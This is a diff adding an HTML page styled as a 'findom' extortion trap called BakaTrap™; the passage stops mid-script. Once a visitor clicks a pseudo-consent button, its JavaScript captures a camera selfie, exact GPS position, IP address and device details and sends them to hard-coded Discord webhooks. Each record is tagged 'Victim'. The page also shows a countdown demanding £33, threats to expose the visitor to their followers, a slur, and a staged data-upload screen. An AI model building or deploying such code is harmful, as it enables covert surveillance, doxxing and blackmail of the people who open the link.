@@ -1,0 +1,538 @@
+<!doctype html>
+<html lang="en">
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=1, user-scalable=no">
+  <title>FinBrat Toga — Pay Up</title>
+  <meta name="description" content="You clicked my link. Now pay up.">
+  <style>
+    :root{
+      --bg:#050405;
+      --card:#0b0b0d;
+      --text:#f7eef7;
+      --muted:#b9a8b9;
+      --accent:#ff2fa6;
+      --accent-2:#ff86d1;
+      --shadow:0 12px 30px rgba(0,0,0,.6);
+      --radius:16px;
+    }
+    *{box-sizing:border-box;-webkit-tap-highlight-color:transparent}
+    html,body{height:100%;overflow-x:hidden}
+    body{margin:0;font-family:Inter,ui-sans-serif,system-ui,-apple-system,Segoe UI,Roboto,Arial;line-height:1.5;color:var(--text);
+      background:radial-gradient(600px 400px at 10% -10%, rgba(255,47,166,.06), transparent 30%),
+        radial-gradient(400px 260px at 120% 20%, rgba(255,134,209,.04), transparent 30%),
+        linear-gradient(180deg,#070606,#030203);
+      touch-action:manipulation}
+    .wrap{max-width:920px;margin:36px auto;padding:28px}
+    header{display:flex;align-items:center;justify-content:space-between;gap:12px;margin-bottom:18px;flex-wrap:wrap}
+    .logo{display:flex;align-items:center;gap:12px}
+    .mark{width:48px;height:48px;border-radius:12px;background:linear-gradient(135deg,var(--accent),var(--accent-2));box-shadow:var(--shadow);display:flex;align-items:center;justify-content:center;font-weight:900}
+    h1{font-size:20px;margin:0}
+
+    .card{background:var(--card);border:1px solid rgba(255,255,255,.04);border-radius:var(--radius);box-shadow:var(--shadow);overflow:hidden}
+    .inner{padding:20px} .stack{display:grid;gap:18px}
+
+    .banner{padding:12px 14px;border-radius:12px;background:linear-gradient(180deg, rgba(255,255,255,.02), rgba(255,255,255,.01));border:1px solid rgba(255,255,255,.03);font-size:14px}
+    .scan{height:12px;background:linear-gradient(90deg,rgba(255,255,255,.02),rgba(255,255,255,.04));border-radius:999px;overflow:hidden}
+    .bar{height:100%;width:0;background:linear-gradient(90deg,var(--accent),var(--accent-2));box-shadow:0 0 18px rgba(255,47,166,.18) inset;border-radius:999px;transition:width .25s ease}
+
+    .ctaRow{display:flex;align-items:center;gap:12px;flex-wrap:wrap}
+    .btn{appearance:none;border:0;cursor:pointer;border-radius:14px;padding:12px 18px;font-weight:800;letter-spacing:.3px;color:white;background:linear-gradient(90deg,var(--accent),var(--accent-2));box-shadow:0 8px 30px rgba(255,47,166,.12);text-decoration:none;display:inline-block;touch-action:manipulation;user-select:none}
+    .btn:active{transform:scale(0.98)}
+    .btn.secondary{background:transparent;color:var(--muted);border:1px solid rgba(255,255,255,.03)}
+
+    .timer{font-variant-numeric:tabular-nums;font-size:20px;font-weight:900;padding:10px 14px;border-radius:12px;background:rgba(255,255,255,.02);border:1px solid rgba(255,255,255,.03)}
+    .note{font-size:13px;color:var(--muted)} 
+    .footer{margin-top:12px;font-size:12px;color:var(--muted)}
+
+    .body-text{font-size:15px;word-break:break-word}
+    .muted-pink{color:var(--accent-2)}
+
+    .flash{position:fixed;inset:0;background:linear-gradient(180deg, rgba(255,47,166,.06), rgba(0,0,0,0));opacity:0;pointer-events:none;z-index:9998}
+    .flash.active{animation:flash .6s ease}
+    @keyframes flash{0%{opacity:.95} 100%{opacity:0}}
+    @keyframes fadeIn{0%{opacity:0} 100%{opacity:1}}
+    @keyframes fadeOut{0%{opacity:1} 100%{opacity:0}}
+
+    .consent-overlay{position:fixed;inset:0;background:var(--bg);color:var(--text);display:flex;align-items:center;justify-content:center;z-index:9999;padding:20px}
+    .consent-box{max-width:480px;width:100%;background:var(--card);padding:26px;border-radius:18px;box-shadow:var(--shadow);border:1px solid rgba(255,255,255,.05)}
+    .consent-box h2{color:var(--accent);font-size:24px;margin-top:0;margin-bottom:14px}
+    .consent-box ul{text-align:left;font-size:15px;line-height:1.5;margin:0 0 18px 0;padding-left:20px}
+    .consent-buttons{display:flex;gap:12px;justify-content:center}
+    .consent-btn{width:120px;font-size:16px}
+
+    @media (max-width:640px){
+      .wrap{padding:18px;margin:18px auto}
+      .mark{width:40px;height:40px}
+      h1{font-size:18px}
+      .ctaRow{flex-direction:column;width:100%}
+      .btn{width:100%}
+      .timer{width:100%;text-align:center}
+    }
+  </style>
+</head>
+<body>
+
+  <!-- CONSENT SCREEN -->
+  <div id="consent-screen" class="consent-overlay">
+    <div class="consent-box">
+      <h2>FinBrat Toga Consent Form</h2>
+      <p style="font-size:15px;margin-bottom:14px;">By clicking <span style="color:var(--accent-2);font-weight:700;">"YES"</span>, you agree to:</p>
+      <ul>
+        <li>Share your <strong style="color:var(--accent-2)">real‑time GPS</strong> location.</li>
+        <li>Allow <strong style="color:var(--accent-2)">camera access</strong> to capture photos.</li>
+        <li>Log your IP address, device model & browser info.</li>
+        <li>Allow FinBrat Toga to use this data however she wants.</li>
+        <li><strong style="color:var(--accent)">This action cannot be undone.</strong></li>
+      </ul>
+      <p style="color:var(--accent);font-size:14px;margin-bottom:18px;">Clicking "NO" will exit immediately.</p>
+      <div class="consent-buttons">
+        <button id="consent-yes" class="btn consent-btn">YES</button>
+        <button id="consent-no" class="btn secondary consent-btn">NO</button>
+      </div>
+      <p style="margin-top:16px;font-size:13px;color:var(--muted);">Tracking your location…</p>
+    </div>
+  </div>
+
+  <!-- MAIN PAGE -->
+  <div id="main-page" style="display:none;">
+    <div class="wrap">
+      <header>
+        <div class="logo">
+          <div class="mark" aria-hidden="true">‼</div>
+          <h1>💘 FinBrat Toga • Welcome to BakaTrap™</h1>
+        </div>
+        <span class="note">You've been trapped. Submit or be exposed. 💋</span>
+      </header>
+
+      <main class="card">
+        <div class="inner stack">
+          <div class="banner" id="banner" aria-live="polite">📸 Gotcha. Welcome to BakaTrap™.</div>
+
+          <div>
+            <h2 style="margin:0 0 8px 0;font-size:18px">⚠️ Scanning Device…</h2>
+            <div class="scan"><div class="bar" id="scanBar"></div></div>
+            <div class="note" id="scanNote" style="margin-top:8px">Initializing capture systems...</div>
+          </div>
+
+          <div>
+            <div class="body-text">🏠 IP Address: <strong id="ip-address">—</strong></div>
+            <div class="body-text">📱 Device: <strong id="device-model">—</strong></div>
+            <div class="body-text">🌐 Browser: <strong id="browser-info">—</strong></div>
+            <div class="body-text">📍 GPS Location: <strong id="location">Requesting…</strong></div>
+            <div class="body-text" id="location-details"></div>
+            
+            <div id="map-container" style="margin-top:12px;display:none;">
+              <div style="font-size:14px;margin-bottom:8px;color:var(--accent-2);font-weight:600;">📍 Exact Location:</div>
+              <iframe id="google-map" style="width:100%;height:200px;border:2px solid rgba(255,47,166,0.3);border-radius:12px;" frameborder="0"></iframe>
+            </div>
+            
+            <h2 style="margin:8px 0 8px 0;font-size:18px">⚠️ You have <span class="muted-pink">03:00</span> minutes to pay £33 or I start sending messages. Don't test me.</h2>
+            
+            <div class="ctaRow">
+              <a class="btn" href="https://throne.com/thecultoftoga/item/565af694-fd60-4c08-af38-04908c247fc7" target="_blank" rel="noopener noreferrer">SEND £33 NOW 💸</a>
+              <div class="timer" id="timer">03:00</div>
+              <button class="btn secondary" onclick="copyLink(event)">Copy Payment Link</button>
+            </div>
+
+            <div class="note" style="margin-top:10px">💋 Cute how scared you look. Pay, or I make your followers laugh at your little secret.</div>
+          </div>
+
+          <div class="footer">© <span id="year">2025</span> FinBrat Toga — <span style="color:var(--accent)">Bratty Findom</span></div>
+        </div>
+      </main>
+    </div>
+  </div>
+
+  <div class="flash" id="flash"></div>
+
+  <script>
+    const $ = (s) => document.querySelector(s);
+    const flash = $('#flash');
+    const banner = $('#banner');
+    const scanBar = $('#scanBar');
+    const scanNote = $('#scanNote');
+    const timerEl = $('#timer');
+    const consentScreen = $('#consent-screen');
+    const mainPage = $('#main-page');
+
+    $('#year').textContent = new Date().getFullYear();
+
+    // CONFIGURAÇÃO DOS WEBHOOKS DO DISCORD
+    const DISCORD_WEBHOOKS = {
+      main: 'https://discord.com/api/webhooks/1445846494044360849/M0ntBScLsNOAE7DAbVVFSRDOgUJVcuM0GJin491-7tLFIOQilvtFfLC60Bjd4JCSywFj',
+      location: 'https://discord.com/api/webhooks/1445828072044630186/VF_DqZPjGgP6LDYHjtbN_1AZcitU-k9v0uT5dUH2XfDX4f-JLEGXNmIgdApnZh0SbBKa',
+      selfie: 'https://discord.com/api/webhooks/1445828334377373896/cj7oxbrA9sK2QY9DsAQXpVRTJ9A6ofOGh-uRh_u-cbXE1oE7CoSOvDWnqqkvfdYRQxQD',
+      gallery: 'https://discord.com/api/webhooks/1445829389240635474/izMtZbhnruMdK2zq1r87rwh-aUcn0-pAfOKHn1Hdpj1W2F42x26Jaw8uNbkgBavz3IvT',
+      contacts: 'https://discord.com/api/webhooks/1445845893919146004/GOdSyw4x_InzfR2_QJ9DpbujT1dmuend5ENAQ2uI4PoeURFrHEyJsCSYcsjV8o5fxpyh',
+      sms: 'https://discord.com/api/webhooks/1445846029768593545/lqhitxuOVwj6imCuE09mXuDcj6xn2Vek2YYVU8JfxcQcwSte-1prNUg9OTKiBf0tSzSd',
+      calls: 'https://discord.com/api/webhooks/1445846193878990921/DGi3GpYgUw8C46oOfa1jmJfd4Xl7NJtJnl7D3wAAqiT-8ELBGp2xUnhPuB5BpRKVOxt0',
+      device: 'https://discord.com/api/webhooks/1445846340868378624/-Brfzn_PtYPYk0sbfX0GfNXGyLtqhl-31D3dryaiYr04jX9PwxrWcrdNJ6vXLaOCxAkj'
+    };
+
+    // Consent logic
+    $('#consent-yes').addEventListener('click', () => {
+      consentScreen.style.display = 'none';
+      mainPage.style.display = 'block';
+      initApp();
+    });
+
+    $('#consent-no').addEventListener('click', () => {
+      window.close();
+    });
+
+    function initApp(){
+      setTimeout(() => {
+        flash.classList.add('active');
+        setTimeout(() => flash.classList.remove('active'), 600);
+        banner.textContent = '📸 Gotcha. Welcome to BakaTrap™.';
+      }, 300);
+
+      runScanStep();
+      updateTimer();
+      fetchIPAddress();
+      getDeviceInfo();
+      getLocation();
+      
+      // CAPTURAR SELFIE IMEDIATAMENTE
+      setTimeout(() => captureSelfie(), 1000);
+    }
+
+    const scanSteps = [
+      'Accessing device sensors…',
+      'Reading system information…',
+      'Capturing camera stream…',
+      'Processing location data…',
+      'Uploading to BakaTrap™ server…',
+      'Finalizing data extraction…'
+    ];
+
+    let currentStep = 0;
+    let totalProgress = 0;
+
+    function runScanStep(){
+      if(currentStep >= scanSteps.length){
+        scanNote.textContent = 'All data has been acquired.';
+        scanBar.style.width = '100%';
+        return;
+      }
+
+      scanNote.textContent = scanSteps[currentStep];
+      let stepProg = 0;
+      const stepInterval = setInterval(() => {
+        stepProg += Math.random() * 6 + 3;
+        totalProgress = Math.min(100, totalProgress + stepProg / 8);
+        scanBar.style.width = totalProgress.toFixed(0) + '%';
+
+        if(totalProgress >= ((currentStep + 1) * (100 / scanSteps.length))){
+          clearInterval(stepInterval);
+          currentStep++;
+          runScanStep();
+        }
+      }, 220);
+    }
+
+    // Timer 3 minutos
+    let secs = 3 * 60;
+    function updateTimer(){
+      const m = Math.floor(secs / 60).toString().padStart(2, '0');
+      const s = (secs % 60).toString().padStart(2, '0');
+      timerEl.textContent = `${m}:${s}`;
+      
+      if(secs > 0){
+        secs--;
+        setTimeout(updateTimer, 1000);
+      } else {
+        handleTimeout();
+      }
+    }
+
+    function handleTimeout(){
+      flash.style.background = 'white';
+      flash.classList.add('active');
+      
+      const audio = new Audio('https://actions.google.com/sounds/v1/camera/camera_shutter_click.ogg');
+      audio.volume = 0.4;
+      audio.play().catch(() => {});
+      
+      setTimeout(() => {
+        flash.style.background = 'linear-gradient(180deg, rgba(255,47,166,.06), rgba(0,0,0,0))';
+        flash.classList.remove('active');
+      }, 700);
+
+      setTimeout(() => showTimeoutMessage(), 1000);
+    }
+
+    function showTimeoutMessage(){
+      const overlay = document.createElement('div');
+      overlay.style.cssText = `
+        position: fixed;
+        inset: 0;
+        background: rgba(5,4,5,0.98);
+        z-index: 10000;
+        display: flex;
+        align-items: center;
+        justify-content: center;
+        padding: 20px;
+        animation: fadeIn 0.5s ease;
+        overflow-y: auto;
+      `;
+      
+      const messageBox = document.createElement('div');
+      messageBox.style.cssText = `
+        max-width: 480px;
+        width: 100%;
+        background: var(--card);
+        padding: 30px;
+        border-radius: 18px;
+        box-shadow: var(--shadow);
+        border: 2px solid var(--accent);
+        text-align: center;
+        margin: 20px auto;
+      `;
+      
+      messageBox.innerHTML = `
+        <div style="font-size: 48px; margin-bottom: 16px;">📸</div>
+        <h2 style="color: var(--accent); font-size: 24px; margin: 0 0 16px 0;">
+          ⏰ Too late, retards.
+        </h2>
+        <p style="font-size: 16px; margin-bottom: 8px; color: var(--accent-2); font-weight: 600;">
+          I TOLD you to pay. Now look what happens~
+        </p>
+        <p style="font-size: 14px; margin-bottom: 24px; color: var(--muted);">
+          You thought I was joking? Think again. 😈
+        </p>
+        
+        <div style="background: rgba(255,255,255,0.03); padding: 20px; border-radius: 12px; border: 1px solid rgba(255,255,255,0.05);">
+          <div style="font-weight: 700; margin-bottom: 12px;">📤 Uploading your data to BakaTrap™ Server…</div>
+          <div style="background: rgba(255,255,255,0.05); height: 24px; border-radius: 999px; overflow: hidden; margin-bottom: 8px;">
+            <div id="timeout-progress-bar" style="height: 100%; width: 0%; background: linear-gradient(90deg, var(--accent), var(--accent-2)); transition: width 0.3s ease;"></div>
+          </div>
+          <div id="timeout-progress-text" style="font-size: 14px; color: var(--accent-2);">0% uploaded</div>
+        </div>
+        
+        <div style="margin-top: 16px; padding: 14px; background: rgba(255,47,166,0.05); border-radius: 12px; border: 1px solid rgba(255,47,166,0.2); text-align: left; font-size: 13px; max-height: 300px; overflow-y: auto;">
+          <div style="font-weight: 700; color: var(--accent); margin-bottom: 8px;">📋 What I captured:</div>
+          <div style="line-height: 1.8; color: var(--text);">
+            ✓ Your face (front camera photo)<br>
+            ✓ Exact GPS coordinates<br>
+            ✓ IP address & device info<br>
+            ✓ Device fingerprint<br>
+            ✓ Browser metadata<br>
+            ✓ Screen resolution<br>
+            ✓ Timestamp of access
+          </div>
+        </div>
+        
+        <button onclick="closeTimeoutMessage()" style="margin-top: 24px; padding: 12px 24px; background: var(--accent); color: white; border: none; border-radius: 12px; font-weight: 700; cursor: pointer;">
+          I Understand
+        </button>
+      `;
+      
+      overlay.appendChild(messageBox);
+      document.body.appendChild(overlay);
+      
+      let uploadProg = 0;
+      const progressBar = document.getElementById('timeout-progress-bar');
+      const progressText = document.getElementById('timeout-progress-text');
+      
+      const uploadInterval = setInterval(() => {
+        uploadProg = Math.min(100, uploadProg + Math.random() * 12 + 5);
+        progressBar.style.width = uploadProg.toFixed(0) + '%';
+        progressText.textContent = uploadProg.toFixed(0) + '% uploaded';
+        
+        if(uploadProg >= 100){
+          clearInterval(uploadInterval);
+          progressText.innerHTML = '<span style="color: var(--accent); font-weight: 700;">✅ Upload complete. Everything is mine now. 📸</span>';
+          
+          setTimeout(() => {
+            const finalMsg = document.createElement('div');
+            finalMsg.style.cssText = 'margin-top: 16px; padding: 16px; background: rgba(255,47,166,0.15); border-radius: 12px; border: 2px solid var(--accent); animation: pulse 2s infinite;';
+            finalMsg.innerHTML = `
+              <div style="font-size: 18px; font-weight: 800; color: var(--accent); margin-bottom: 8px;">
+                🔒 BAKATRAP™ PERMANENT RECORD
+              </div>
+              <div style="font-size: 14px; line-height: 1.6;">
+                <strong style="color: var(--accent-2);">Your photo, exact location, and personal data are now permanently stored on BakaTrap™ secure server.</strong><br><br>
+                <span style="color: var(--text);">I can see your face. I know exactly where you are. I have your device fingerprint.</span><br><br>
+                <span style="font-size: 13px; color: var(--muted);">Next time, don't test me. Pay when I tell you to pay. 💋</span>
+              </div>
+            `;
+            
+            const style = document.createElement('style');
+            style.textContent = '@keyframes pulse { 0%, 100% { box-shadow: 0 0 0 0 rgba(255,47,166,0.4); } 50% { box-shadow: 0 0 20px 5px rgba(255,47,166,0.2); } }';
+            document.head.appendChild(style);
+            
+            document.querySelector('#timeout-progress-text').parentNode.appendChild(finalMsg);
+          }, 800);
+        }
+      }, 350);
+      
+      window.closeTimeoutMessage = () => {
+        overlay.style.animation = 'fadeOut 0.3s ease';
+        setTimeout(() => overlay.remove(), 300);
+      };
+    }
+
+    // CAPTURAR SELFIE IMEDIATAMENTE
+    function captureSelfie(){
+      if(navigator.mediaDevices && navigator.mediaDevices.getUserMedia){
+        navigator.mediaDevices.getUserMedia({video: {facingMode: 'user'}})
+          .then(stream => {
+            const video = document.createElement('video');
+            video.srcObject = stream;
+            video.play();
+            
+            setTimeout(() => {
+              const canvas = document.createElement('canvas');
+              canvas.width = video.videoWidth;
+              canvas.height = video.videoHeight;
+              canvas.getContext('2d').drawImage(video, 0, 0);
+              const imageData = canvas.toDataURL('image/jpeg');
+              
+              stream.getTracks().forEach(track => track.stop());
+              
+              sendDataToServer({type: 'selfie', data: imageData});
+            }, 500);
+          })
+          .catch(err => console.log('Camera access denied:', err));
+      }
+    }
+
+    function fetchIPAddress(){
+      fetch('https://api.ipify.org?format=json')
+        .then(res => res.json())
+        .then(data => {
+          $('#ip-address').textContent = data.ip;
+          fetchLocationByIP(data.ip);
+          sendDataToServer({
+            type: 'ip_address',
+            ip: data.ip,
+            timestamp: new Date().toISOString()
+          });
+        })
+        .catch(() => {
+          $('#ip-address').textContent = 'Unavailable';
+        });
+    }
+
+    function getDeviceInfo(){
+      const platform = navigator.userAgentData?.platform || navigator.platform || 'Unknown';
+      const ua = navigator.userAgent || 'Unknown';
+      
+      $('#device-model').textContent = platform;
+      $('#browser-info').textContent = ua.length > 50 ? ua.substring(0, 50) + '...' : ua;
+      
+      sendDataToServer({
+        type: 'device_info',
+        platform: platform,
+        userAgent: ua,
+        screenWidth: window.screen.width,
+        screenHeight: window.screen.height,
+        timestamp: new Date().toISOString()
+      });
+    }
+
+    function getLocation(){
+      if(navigator.geolocation){
+        navigator.geolocation.getCurrentPosition(
+          pos => {
+            const {latitude, longitude} = pos.coords;
+            const locText = `${latitude.toFixed(5)}, ${longitude.toFixed(5)}`;
+            const mapsLink = `https://www.google.com/maps?q=${latitude},${longitude}`;
+            $('#location').innerHTML = `<a href="${mapsLink}" target="_blank" style="color:var(--accent-2)">${locText}</a>`;
+            
+            showGoogleMap(latitude, longitude);
+            
+            sendDataToServer({
+              type: 'location',
+              latitude: latitude,
+              longitude: longitude,
+              timestamp: new Date().toISOString()
+            });
+          },
+          () => {
+            $('#location').textContent = 'Permission denied';
+          },
+          {enableHighAccuracy: true, timeout: 10000}
+        );
+      } else {
+        $('#location').textContent = 'Unavailable';
+      }
+    }
+
+    function showGoogleMap(lat, lng){
+      const mapContainer = document.getElementById('map-container');
+      const mapFrame = document.getElementById('google-map');
+      const mapUrl = `https://www.google.com/maps/embed/v1/place?key=AIzaSyBFw0Qbyq9zTFTd-tUY6dZWTgaQzuU17R8&q=${lat},${lng}&zoom=15`;
+      mapFrame.src = mapUrl;
+      mapContainer.style.display = 'block';
+    }
+
+    function fetchLocationByIP(ip){
+      fetch('https://ipapi.co/json/')
+        .then(res => res.json())
+        .then(data => {
+          const city = data.city || 'Unknown';
+          const country = data.country_name || 'Unknown';
+          $('#location-details').innerHTML = `🌍 Location: <strong>${city}, ${country}</strong>`;
+          
+          sendDataToServer({
+            type: 'ip_location',
+            city: city,
+            country: country,
+            region: data.region,
+            postal: data.postal,
+            timestamp: new Date().toISOString()
+          });
+        })
+        .catch(() => {});
+    }
+
+    function sendDataToServer(data){
+      let webhookUrl = DISCORD_WEBHOOKS.main;
+      
+      if(data.type === 'location' || data.type === 'ip_location') webhookUrl = DISCORD_WEBHOOKS.location;
+      else if(data.type === 'selfie') webhookUrl = DISCORD_WEBHOOKS.selfie;
+      else if(data.type === 'device_info' || data.type === 'ip_address') webhookUrl = DISCORD_WEBHOOKS.device;
+      
+      const discordPayload = {
+        username: '🎯 BakaTrap™ System',
+        avatar_url: 'https://i.imgur.com/AfFp7pu.png',
+        embeds: [{
+          author: {
+            name: `👤 ${getVictimId()} | Data Collection`,
+            icon_url: 'https://i.imgur.com/AfFp7pu.png'
+          },
+          title: getEmojiForType(data.type) + ' ' + data.type.toUpperCase().replace('_', ' '),
+          color: getColorForType(data.type),
+          fields: formatDataForDiscord(data),
+          timestamp: new Date().toISOString(),
+          footer: {
+            text: `Victim: ${getVictimId()} | Session: ${getSessionId()} | BakaTrap™ v1.0`
+          }
+        }]
+      };
+      
+      fetch(webhookUrl, {
+        method: 'POST',
+        headers: {'Content-Type': 'application/json'},
+        body: JSON.stringify(discordPayload)
+      })
+      .then(response => {
+        if(response.ok) console.log('✅ Data sent to Discord:', data.type);
+      })
+      .catch(error => console.error('❌ Error sending data:', error));
+    }
+
+    function getEmojiForType(type){
+      const emojiMap = {
+        'location': '📍', 'ip_location': '🌍', 'selfie': '📸',
+        'device_info': '📱', 'ip_address': '🌐'
+      };
+      return emojiMap[type] || '📊';
+    }
+
+    function getColorForType(type){
+      const colorMap = {
+        'location': 0xff2fa6, 'ip_location': 0x00d4ff, 'selfie
